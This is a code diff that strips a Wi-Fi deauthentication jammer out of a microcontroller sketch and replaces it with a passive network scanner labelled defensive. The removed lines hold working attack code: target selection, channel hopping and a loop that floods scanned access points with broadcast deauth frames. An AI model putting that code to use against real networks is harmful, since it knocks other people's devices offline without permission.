@@ -1,354 +1,135 @@
-#undef max
-#include "vector"
-#include "wifi_conf.h"
-#include "map"
-#include "src/packet-injection/packet-injection.h"
-#include "wifi_util.h"
-#include "wifi_structures.h"
-#include "debug.h"
-#include "WiFi.h"
-#include "WiFiServer.h"
-#include "WiFiClient.h"
-#include "webui.h"
+#include <ESP8266WiFi.h>
+#include <ESP8266WebServer.h>
+extern "C" {
+  #include "user_interface.h"
+}
 
-void handleRoot(WiFiClient &client);
-void handle404(WiFiClient &client);
+const char* AP_SSID = "D1Mini_Analyzer";
+const char* AP_PASS = "12345678";
 
-// LEDs:
-//  Red: System usable, Web server active etc.
-//  Green: Web Server communication happening
-//  Blue: Deauth-Frame being sent
+ESP8266WebServer server(80);
+String lastStatus = "Ready (Defensive Scan & AP)";
 
-typedef struct {
-  String ssid;
-  String bssid_str;
-  uint8_t bssid[6];
-  short rssi;
-  uint8_t channel;
-} WiFiScanResult;
+const char PAGE_HTML[] PROGMEM = R"=====(
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>WeMos D1 Analyzer</title>
+<style>
+  body{margin:0;padding:16px;background:#0b101b;color:#e6eef8;font-family:system-ui,sans-serif}
+  .wrap{max-width:860px;margin:0 auto}
+  .card{background:#131c2e;border:1px solid #283852;border-radius:12px;padding:14px;margin-bottom:12px}
+  h1,h3{margin:0 0 8px;color:#38bdf8}
+  button{background:#38bdf8;color:#07111f;border:0;border-radius:8px;padding:8px 12px;font-weight:700;cursor:pointer}
+  table{width:100%;border-collapse:collapse}
+  th,td{padding:8px;border-bottom:1px solid #233149;text-align:left;font-size:.86rem}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="card">
+    <h1>WeMos D1 Wi-Fi Analyzer</h1>
+    <div id="st">Loading...</div>
+    <div style="margin-top:10px;display:flex;gap:8px">
+      <button type="button" onclick="scanNet()">Scan Networks</button>
+      <button type="button" onclick="refreshSt()">Refresh</button>
+    </div>
+  </div>
+  <div class="card">
+    <h3>Connected AP Clients</h3>
+    <table><thead><tr><th>#</th><th>MAC</th></tr></thead><tbody id="clients"></tbody></table>
+  </div>
+  <div class="card">
+    <h3>Nearby APs</h3>
+    <table><thead><tr><th>SSID</th><th>Ch</th><th>RSSI</th></tr></thead><tbody id="aps"></tbody></table>
+  </div>
+</div>
+<script>
+function esc(s){return String(s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));}
+function refreshSt(){
+  var x=new XMLHttpRequest(); x.open('GET','/api/status',true);
+  x.onload=function(){
+    if(x.status!==200)return;
+    var d=JSON.parse(x.responseText);
+    document.getElementById('st').textContent=d.status+' | Heap: '+(d.heap/1024).toFixed(1)+' KB';
+    document.getElementById('clients').innerHTML=d.clients.length?d.clients.map((m,i)=>'<tr><td>'+(i+1)+'</td><td>'+esc(m)+'</td></tr>').join(''):'<tr><td colspan="2">None</td></tr>';
+  }; x.send();
+}
+function scanNet(){
+  var x=new XMLHttpRequest(); x.open('GET','/api/scan',true);
+  x.onload=function(){
+    if(x.status!==200)return;
+    var d=JSON.parse(x.responseText);
+    d.aps.sort((a,b)=>b.rssi-a.rssi);
+    document.getElementById('aps').innerHTML=d.aps.map(a=>'<tr><td>'+esc(a.ssid||'[Hidden]')+'</td><td>'+a.ch+'</td><td>'+a.rssi+' dBm</td></tr>').join('');
+  }; x.send();
+}
+refreshSt(); scanNet();
+</script>
+</body>
+</html>
+)=====";
 
-char *ssid = "WiFi-Deauther-BW16";
-char *pass = "12345678";
+String escJson(const String& s) {
+  String out = s;
+  out.replace("\\", "\\\\");
+  out.replace("\"", "\\\"");
+  return out;
+}
 
-int current_channel = 1;
-std::vector<WiFiScanResult> scan_results;
-std::map<int, std::vector<int>> deauth_channels;
-std::vector<int> chs_idx;
-uint32_t current_ch_idx = 0;
-uint32_t sent_frames = 0;
+String macFmt(const uint8_t* m) {
+  char b[18];
+  snprintf(b, sizeof(b), "%02X:%02X:%02X:%02X:%02X:%02X", m[0],m[1],m[2],m[3],m[4],m[5]);
+  return String(b);
+}
 
-WiFiServer server(80);
-uint8_t deauth_bssid[6];
-uint16_t deauth_reason = 2;
+void handleRoot() {
+  server.send_P(200, "text/html", PAGE_HTML);
+}
 
-int frames_per_deauth = 5;
-int send_delay = 5;
-bool isDeauthing = false;
-bool led = true;
-uint32_t last_action_ms = 0;
-bool isResting = false;
-
-rtw_result_t scanResultHandler(rtw_scan_handler_result_t *scan_result) {
-  rtw_scan_result_t *record;
-  if (scan_result->scan_complete == 0) {
-    record = &scan_result->ap_details;
-    record->SSID.val[record->SSID.len] = 0;
-    WiFiScanResult result;
-    result.ssid = String((const char *)record->SSID.val);
-    result.channel = record->channel;
-    result.rssi = record->signal_strength;
-    memcpy(&result.bssid, &record->BSSID, 6);
-    char bssid_str[] = "XX:XX:XX:XX:XX:XX";
-    snprintf(bssid_str, sizeof(bssid_str), "%02X:%02X:%02X:%02X:%02X:%02X", result.bssid[0], result.bssid[1], result.bssid[2], result.bssid[3], result.bssid[4], result.bssid[5]);
-    result.bssid_str = bssid_str;
-    scan_results.push_back(result);
+void handleStatus() {
+  struct station_info* info = wifi_softap_get_station_info();
+  String list = "[";
+  bool first = true;
+  while (info != nullptr) {
+    if (!first) list += ",";
+    list += "\"" + macFmt(info->bssid) + "\"";
+    first = false;
+    info = STAILQ_NEXT(info, next);
   }
-  return RTW_SUCCESS;
+  list += "]";
+  wifi_softap_free_station_info();
+
+  String json = "{\"status\":\"" + escJson(lastStatus) + "\",\"heap\":" + String(ESP.getFreeHeap()) + ",\"clients\":" + list + "}";
+  server.send(200, "application/json", json);
 }
 
-int scanNetworks() {
-  DEBUG_SER_PRINT("Scanning WiFi networks (5s)...");
-  scan_results.clear();
-  if (wifi_scan_networks(scanResultHandler, NULL) == RTW_SUCCESS) {
-    delay(5000);
-    DEBUG_SER_PRINT(" done!\n");
-    return 0;
-  } else {
-    DEBUG_SER_PRINT(" failed!\n");
-    return 1;
+void handleScan() {
+  int n = WiFi.scanNetworks(false, true);
+  String json = "{\"aps\":[";
+  for (int i = 0; i < n; i++) {
+    if (i > 0) json += ",";
+    json += "{\"ssid\":\"" + escJson(WiFi.SSID(i)) + "\",\"ch\":" + String(WiFi.channel(i)) + ",\"rssi\":" + String(WiFi.RSSI(i)) + "}";
   }
-}
-
-String parseRequest(String request) {
-  int path_start = request.indexOf(' ');
-  if (path_start < 0) return "/";
-  path_start += 1;
-  int path_end = request.indexOf(' ', path_start);
-  if (path_end < 0) return "/";
-  return request.substring(path_start, path_end);
-}
-
-std::vector<std::pair<String, String>> parsePost(String &request) {
-    std::vector<std::pair<String, String>> post_params;
-
-    // Find the start of the body
-    int body_start = request.indexOf("\r\n\r\n");
-    if (body_start == -1) {
-        return post_params; // Return an empty vector if no body found
-    }
-    body_start += 4;
-
-    // Extract the POST data
-    String post_data = request.substring(body_start);
-
-    int start = 0;
-    int end = post_data.indexOf('&', start);
-
-    // Loop through the key-value pairs
-    while (end != -1) {
-        String key_value_pair = post_data.substring(start, end);
-        int delimiter_position = key_value_pair.indexOf('=');
-
-        if (delimiter_position != -1) {
-            String key = key_value_pair.substring(0, delimiter_position);
-            String value = key_value_pair.substring(delimiter_position + 1);
-            post_params.push_back({key, value}); // Add the key-value pair to the vector
-        }
-
-        start = end + 1;
-        end = post_data.indexOf('&', start);
-    }
-
-    // Handle the last key-value pair
-    String key_value_pair = post_data.substring(start);
-    int delimiter_position = key_value_pair.indexOf('=');
-    if (delimiter_position != -1) {
-        String key = key_value_pair.substring(0, delimiter_position);
-        String value = key_value_pair.substring(delimiter_position + 1);
-        post_params.push_back({key, value});
-    }
-
-    return post_params;
-}
-
-String makeResponse(int code, String content_type) {
-  String response = "HTTP/1.1 " + String(code) + " OK\n";
-  response += "Content-Type: " + content_type + "\n";
-  response += "Connection: close\n\n";
-  return response;
-}
-
-String makeRedirect(String url) {
-  String response = "HTTP/1.1 307 Temporary Redirect\n";
-  response += "Location: " + url;
-  return response;
-}
-
-void handleRoot(WiFiClient &client) {
-  sendHeader(client);
-
-  std::vector<WiFiScanResultUI> net24, net5;
-  for (uint32_t i = 0; i < scan_results.size(); i++) {
-    WiFiScanResultUI ui = {scan_results[i].ssid, scan_results[i].bssid_str, scan_results[i].rssi, scan_results[i].channel, (int)i};
-    if (scan_results[i].channel <= 14) net24.push_back(ui);
-    else net5.push_back(ui);
-  }
-
-  String status = "Idle";
-  if (isDeauthing) {
-    uint8_t ch;
-    wext_get_channel(WLAN0_NAME, &ch);
-    status = (ch == current_channel) ? "Sync" : "Jam";
-  }
-
-  sendMainUI(client, net24, net5, isDeauthing, sent_frames, frames_per_deauth);
-  sendFooter(client);
-}
-
-void handle404(WiFiClient &client) {
-  String response = makeResponse(404, "text/plain");
-  response += "Not found!";
-  client.write(response.c_str());
+  json += "]}";
+  WiFi.scanDelete();
+  server.send(200, "application/json", json);
 }
 
 void setup() {
-  pinMode(LED_R, OUTPUT);
-  pinMode(LED_G, OUTPUT);
-  pinMode(LED_B, OUTPUT);
-
-  DEBUG_SER_INIT();
-  WiFi.apbegin(ssid, pass, (char *)String(current_channel).c_str());
-
-  scanNetworks();
-
-#ifdef DEBUG
-  for (uint i = 0; i < scan_results.size(); i++) {
-    DEBUG_SER_PRINT(scan_results[i].ssid + " ");
-    for (int j = 0; j < 6; j++) {
-      if (j > 0) DEBUG_SER_PRINT(":");
-      DEBUG_SER_PRINT(scan_results[i].bssid[j], HEX);
-    }
-    DEBUG_SER_PRINT(" " + String(scan_results[i].channel) + " ");
-    DEBUG_SER_PRINT(String(scan_results[i].rssi) + "\n");
-  }
-#endif
-
+  Serial.begin(115200);
+  WiFi.persistent(false);
+  WiFi.mode(WIFI_AP_STA);
+  WiFi.softAP(AP_SSID, AP_PASS);
+  server.on("/", handleRoot);
+  server.on("/api/status", handleStatus);
+  server.on("/api/scan", handleScan);
+  server.onNotFound(handleRoot);
   server.begin();
-
-  if (led) {
-    digitalWrite(LED_R, HIGH);
-  }
 }
 
 void loop() {
-  WiFiClient client = server.available();
-  if (client.connected()) {
-    if (led) {
-      digitalWrite(LED_G, HIGH);
-    }
-    String request;
-    while (client.connected()) {
-      if (client.available()) {
-        char c = client.read();
-        request += c;
-        if (request.endsWith("\r\n\r\n")) {
-          // Found end of headers, wait a tiny bit for body if it's a POST
-          if (request.startsWith("POST")) {
-            unsigned long start = millis();
-            while (millis() - start < 50) { // 50ms timeout for body
-              if (client.available()) request += (char)client.read();
-            }
-          }
-          break;
-        }
-      }
-    }
-    DEBUG_SER_PRINT(request);
-    String path = parseRequest(request);
-    DEBUG_SER_PRINT("\nRequested path: " + path + "\n");
-
-    if (path == "/") {
-      handleRoot(client);
-    } else if (path == "/stats") {
-      String mode = "Idle";
-      if (isDeauthing) {
-        uint8_t ch;
-        wext_get_channel(WLAN0_NAME, &ch);
-        mode = (ch == current_channel) ? "Resting" : "Attacking";
-      }
-      String json = "{\"status\":\"" + String(isDeauthing ? "Active" : "Idle") + "\",";
-      json += "\"mode\":\"" + mode + "\",";
-      json += "\"frames\":\"" + String(sent_frames) + "\",";
-      json += "\"batch\":\"" + String(frames_per_deauth) + "\"}";
-      client.print("HTTP/1.1 200 OK\nContent-Type: application/json\nConnection: close\n\n");
-      client.print(json);
-    } else if (path == "/rescan") {
-      client.write(makeResponse(200, "text/plain").c_str());
-      scanNetworks();
-    } else if (path == "/deauth") {
-      std::vector<std::pair<String, String>> post_data = parsePost(request);
-      deauth_channels.clear();
-      chs_idx.clear();
-      for (auto &param : post_data) {
-        if (param.first == "network") {
-          int idx = String(param.second).toInt();
-          int ch = scan_results[idx].channel;
-          deauth_channels[ch].push_back(idx);
-          chs_idx.push_back(ch);
-        } else if (param.first == "reason") {
-          deauth_reason = String(param.second).toInt();
-        }
-      }
-      if (!deauth_channels.empty()) {
-        isDeauthing = true;
-      }
-      client.write(makeResponse(200, "text/plain").c_str());
-    } else if (path == "/setframes") {
-      std::vector<std::pair<String, String>> post_data = parsePost(request);
-      for (auto &param : post_data) {
-        if (param.first == "frames") {
-          int frames = String(param.second).toInt();
-          frames_per_deauth = frames <= 0 ? 5 : frames;
-        }
-      }
-      client.write(makeResponse(200, "text/plain").c_str());
-    } else if (path == "/setdelay") {
-      std::vector<std::pair<String, String>> post_data = parsePost(request);
-      for (auto &param : post_data) {
-        if (param.first == "delay") {
-          int delay = String(param.second).toInt();
-          send_delay = delay <= 0 ? 5 : delay;
-        }
-      }
-      client.write(makeResponse(200, "text/plain").c_str());
-    } else if (path == "/stop") {
-      deauth_channels.clear();
-      chs_idx.clear();
-      isDeauthing = false;
-      client.write(makeResponse(200, "text/plain").c_str());
-    } else if (path == "/led_enable") {
-      led = true;
-      digitalWrite(LED_R, HIGH);
-      client.write(makeResponse(200, "text/plain").c_str());
-    } else if (path == "/led_disable") {
-      led = false;
-      digitalWrite(LED_R, LOW);
-      digitalWrite(LED_G, LOW);
-      digitalWrite(LED_B, LOW);
-      client.write(makeResponse(200, "text/plain").c_str());
-    } else if (path == "/refresh") {
-      client.write(makeRedirect("/").c_str());
-    } else {
-      handle404(client);
-    }
-
-    client.stop();
-    if (led) {
-      digitalWrite(LED_G, LOW);
-    }
-  }
-  
-  if (isDeauthing && !deauth_channels.empty()) {
-    uint32_t now = millis();
-
-    if (isResting) {
-      // SYNC PHASE: Guaranteed 5 seconds on AP channel for STOP command
-      wext_set_channel(WLAN0_NAME, current_channel);
-      if (now - last_action_ms >= 5000) {
-        isResting = false;
-        last_action_ms = now;
-      }
-    } else {
-      // JAM PHASE: 10 seconds of aggressive deauthing
-      int ch = chs_idx[current_ch_idx];
-      wext_set_channel(WLAN0_NAME, ch);
-
-      if (deauth_channels.count(ch)) {
-        std::vector<int>& networks = deauth_channels[ch];
-        if (led) digitalWrite(LED_B, HIGH);
-        for (int idx : networks) {
-          memcpy(deauth_bssid, scan_results[idx].bssid, 6);
-          // High intensity: 50 frames per target per pass
-          for(int f=0; f < 50; f++) {
-            wifi_tx_deauth_frame(deauth_bssid, (void *)"\xFF\xFF\xFF\xFF\xFF\xFF", deauth_reason);
-            sent_frames++;
-          }
-        }
-        if (led) digitalWrite(LED_B, LOW);
-      }
-
-      current_ch_idx = (current_ch_idx + 1) % chs_idx.size();
-
-      // After a full cycle of targets or after 10s, enter SYNC phase
-      if (now - last_action_ms >= 10000) {
-        isResting = true;
-        last_action_ms = now;
-        wext_set_channel(WLAN0_NAME, current_channel);
-      }
-    }
-  } else {
-    isResting = false;
-    wext_set_channel(WLAN0_NAME, current_channel);
-    delay(1);
-  }
+  server.handleClient();
 }
